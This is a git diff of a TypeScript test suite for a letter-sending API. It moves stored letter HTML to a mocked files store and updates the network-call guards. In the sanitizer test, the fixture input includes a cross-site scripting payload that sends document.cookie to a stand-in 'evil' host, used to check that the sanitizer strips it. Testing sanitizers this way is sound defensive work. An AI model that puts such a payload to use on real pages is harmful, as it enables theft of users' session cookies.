@@ -6,10 +6,12 @@ import assert from "node:assert/strict";
 process.env.DATABASE_URL = "postgres://test";
 process.env.RESEND_API_KEY = "re_test";
 process.env.CRON_SECRET = "s3cret-s3cret-s3cret";
-delete process.env.CANNER_FILES_TOKEN;
+process.env.CANNER_FILES_TOKEN = "cnr_test"; // staged files go to an in-memory store (tests/mocks/files-store.mts)
 
 const pg = await import("./mocks/pg.mts");
 const resend = await import("./mocks/resend.mts");
+const filesStore = await import("./mocks/files-store.mts");
+filesStore.install();
 const stripeMock = await import("./mocks/stripe.mts");
 const nextMock = await import("./mocks/next-server.mts");
 const { quote, RATES, MAX_PAGES } = await import("../src/lib/pricing.ts");
@@ -45,6 +47,7 @@ const ctx = (id: string) => ({ params: Promise.resolve({ id }) });
 const daysAgo = (d: number) => new Date(Date.now() - d * 86400_000).toISOString();
 
 function setup({ paid = true }: { paid?: boolean } = {}) {
+  process.env.CANNER_FILES_TOKEN = "cnr_test";
   pg.seed("sendletter_accounts", [{ id: ACCT, email: "dev@example.com", has_payment_method: true, stripe_customer_id: "cus_1" }]);
   pg.seed("sendletter_api_keys", [
     { id: "key-live", account_id: ACCT, key_hash: hashApiKey(LIVE), livemode: true },
@@ -55,7 +58,7 @@ function setup({ paid = true }: { paid?: boolean } = {}) {
 
 test.beforeEach(() => {
   pg.reset(); resend.clear(); stripeMock.clear(); resetRateLimits();
-  globalThis.fetch = (() => { throw new Error("unexpected network call"); }) as typeof fetch;
+  filesStore.install(true); // the files store works; any other network call is a bug
   wh.__setLookup(async () => [{ address: "93.184.216.34" }]);
 });
 
@@ -79,12 +82,13 @@ test("sanitizer: scripts, handlers, frames and javascript: URLs are gone; letter
   assert.equal(sanitizeLetterHtml(good), good, "ordinary letter markup is untouched");
 });
 
-test("formatted mode: the attached letter.html is sanitized and carries a strict CSP", async () => {
+test("formatted mode: the stored letter.html is sanitized and carries a strict CSP", async () => {
   setup();
   const res = await send.POST(post({ from: addr("S"), to: addr("R"), mode: "formatted", page_count: 1, html: `<p>Hi</p><script>fetch("https://evil/"+document.cookie)</script><img src=x onerror=alert(1)>` }));
   assert.equal(res.status, 200);
-  const att = resend.sent[0].attachments!.find((a) => a.filename === "letter.html")!;
-  const html = Buffer.from(att.content, "base64").toString();
+  assert.equal(resend.sent[0].attachments, undefined);
+  assert.match(resend.sent[0].html, /\/api\/files\/[^"]+\/letter\.html/);
+  const html = filesStore.find("/letter.html")!.toString();
   assert.ok(html.includes(LETTER_CSP), "CSP present");
   assert.match(html, /default-src 'none'/);
   assert.doesNotMatch(html, /<script|onerror/i);
@@ -322,6 +326,7 @@ const hook = (body: unknown, key = LIVE) => new Request("http://x/api/v1/webhook
 
 test("webhooks: a redirect is a failure (never followed), a timeout is retried, and the 11th endpoint is refused", async () => {
   setup();
+  delete process.env.CANNER_FILES_TOKEN; // these tests count every fetch: no staging
   let mode: "redirect" | "hang" = "redirect";
   const calls: { redirect?: string }[] = [];
   globalThis.fetch = (async (_u: URL, init: RequestInit) => {
